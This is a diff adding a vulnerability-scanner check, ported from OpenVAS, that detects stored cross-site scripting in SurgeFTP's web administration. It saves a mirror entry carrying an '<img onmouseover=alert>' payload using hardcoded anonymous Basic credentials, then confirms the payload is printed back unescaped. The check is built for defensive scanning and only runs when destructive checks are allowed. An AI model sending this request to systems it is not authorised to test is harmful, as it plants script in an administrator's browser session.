@@ -1,0 +1,132 @@
+# SurgeFTP web administration stored cross-site scripting through mirror settings
+#
+# The SurgeFTP administration page /cgi/surgeftpmgr.cgi (HTTP Basic realm "surgeftp") lets the built-in
+# anonymous account save a mirror whose local directory and remote host are stored and printed back, unescaped,
+# on the mirrors page. The probe saves one mirror carrying a marker <img> element and reads the mirrors page.
+#
+# This feed WRITES to the target (it adds a mirror entry), so it is tagged `destructive` and only runs when the
+# scan request sets allow_destructive: true. The stored entry is inert (its host is the marker markup); the
+# product documents no delete command for it, so it has to be removed in the administration interface.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/gb_surgeftp_web_intr_stored_xss_vuln.nasl (GPL-2.0-only), whose request
+# is kept; the payload carries a per-run token instead of a fixed string.
+uid: bb5029a4-16de-4979-8b08-8871890968cd
+name: "SurgeFTP web administration stored cross-site scripting in mirror settings"
+description: |
+  SurgeFTP 23d6 and earlier store the mirror settings submitted to the web administration page
+  /cgi/surgeftpmgr.cgi and print them back on the mirrors page without HTML escaping, so the
+  script injected in a mirror runs in the browser of the administrator who opens the list.
+
+  This check is destructive, because it adds a mirror entry: it is skipped unless the scan request sets
+  allow_destructive. It requires the web administration to answer with the surgeftp Basic realm, saves a
+  mirror with the built-in anonymous account whose local directory and remote host hold an <img> element with
+  a per-run token, then requests the mirrors page. The finding is reported when the element comes back
+  unescaped. The stored entry is harmless markup and can be deleted in the administration interface.
+category: xss
+cves: []
+severity: low
+confidence_base: 0.30
+tags: [surgeftp, ftp, xss, stored-xss, intrusive, destructive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "OpenVAS/Greenbone NASL 2015/gb_surgeftp_web_intr_stored_xss_vuln.nasl (GPL-2.0-only)"
+
+steps:
+  - id: init-realm
+    action: set_var
+    var_name: realm
+    var_value: {status: 0, headers: {}}
+
+  - id: init-save
+    action: set_var
+    var_name: saved
+    var_value: {status: 0, body: ""}
+
+  - id: init-list
+    action: set_var
+    var_name: listed
+    var_value: {status: 0, body: ""}
+
+  - id: realm-probe
+    action: http_request
+    method: GET
+    path: "/cgi/surgeftpmgr.cgi"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: realm
+
+  - id: is-surgeftp
+    action: script
+    code: |
+      let h = if type_of(realm.headers) == "map" && realm.headers.contains("www-authenticate") { tolower(realm.headers["www-authenticate"]) } else { "" };
+      realm.status == 401 && h.contains("realm=\"surgeftp")
+    store_as: is_surge
+
+  - id: build
+    action: script
+    code: |
+      let tok = "noctis" + rand_hex(6);
+      let p = "<img src=x onmouseover=alert(\"" + tok + "\")>";
+      #{ tok: tok, payload: p,
+         body: "mirrorid=-1&mirror_ssl=TRUE&lcl=" + url_encode(p) + "&remote_host=" + url_encode(p) + "&remote_path=%2Fpub%2Fxxxx&use_full_path_local=TRUE&files=*.zip%2C*.tar.Z&xdelay=1440&user=anonymous&pass=noctis&cmd_mirror_save.x=23&cmd_mirror_save.y=16" }
+    store_as: x
+
+  - id: save-mirror
+    action: http_request
+    method: POST
+    path: "/cgi/surgeftpmgr.cgi"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+      Authorization: "Basic YW5vbnltb3VzOmFub255bW91cw=="
+    body: "{{x.body}}"
+    condition: "is_surge == true"
+    store_as: saved
+
+  - id: saved-ok
+    action: script
+    code: |
+      let b = if type_of(saved.body) == "string" { saved.body } else { "" };
+      saved.status == 200 && b.contains(">Mirror settings <")
+    store_as: save_ok
+
+  - id: list-mirrors
+    action: http_request
+    method: GET
+    path: "/cgi/surgeftpmgr.cgi?cmd=mirrors"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Authorization: "Basic YW5vbnltb3VzOmFub255bW91cw=="
+    condition: "save_ok == true"
+    store_as: listed
+
+  - id: unescaped
+    action: script
+    code: |
+      let b = if type_of(listed.body) == "string" { listed.body } else { "" };
+      listed.status == 200 && b.contains(x.payload) && b.contains("Mirrors")
+    store_as: hit
+
+  - id: report
+    action: match
+    source: x.tok
+    pattern: "^noctis"
+    condition: "hit == true"
+    on_match:
+      finding:
+        title: "SurgeFTP stored cross-site scripting in mirror settings"
+        description: "A mirror saved through /cgi/surgeftpmgr.cgi was printed back on the mirrors page with its <img> markup unescaped, so script stored in mirror settings runs in the administrator's browser."
+        remediation: "Upgrade SurgeFTP to a release later than 23d6, restrict the administration interface to trusted addresses, remove the anonymous administration account, and delete the test mirror entry."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST /cgi/surgeftpmgr.cgi saved a mirror with the marker {{x.tok}}; GET /cgi/surgeftpmgr.cgi?cmd=mirrors returned the <img> element unescaped"
